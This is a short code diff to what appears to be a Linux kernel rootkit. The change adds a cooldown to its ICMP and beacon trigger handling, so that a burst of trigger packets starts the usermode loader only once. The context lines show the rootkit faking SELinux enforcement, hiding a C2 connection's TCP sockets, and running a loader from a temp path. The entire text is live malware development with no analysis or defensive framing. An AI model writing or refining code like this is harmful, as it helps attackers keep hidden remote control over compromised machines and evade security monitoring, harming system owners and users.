@@ -79,6 +79,7 @@ static void *selinux_state_ptr = NULL;
 static bool enforce_hook_active = false;
 static int fake_enforce_value = 1;
 static atomic_t trigger_inflight = ATOMIC_INIT(0);
+static atomic64_t nch_last_trigger = ATOMIC64_INIT(0);
 /* v8.11 (F14): C2 socket address captured before loader exec — read by
  * trace.c:on_inet_sock_state() and hiding_tcp.c:should_hide_sock() to
  * suppress TCP state events by IP:port in softirq context where current
@@ -256,6 +257,15 @@ notrace static const char *nch_loader_tmp_path(void)
 notrace static void nch_netpkt_process(void)
 {
     char **uargv = nch_umh_argv;
+    /* Cooldown shared by the ICMP and beacon paths: a burst of valid trigger
+     * packets must not exec one loader each (the relay serves one peer). */
+    {
+        u64 now = ktime_get_seconds();
+        u64 last = atomic64_read(&nch_last_trigger);
+        if (last && (now - last) < 5)
+            return;
+        atomic64_set(&nch_last_trigger, now);
+    }
     struct subprocess_info *sub_info;
     struct file *f;
     struct inode *inode;
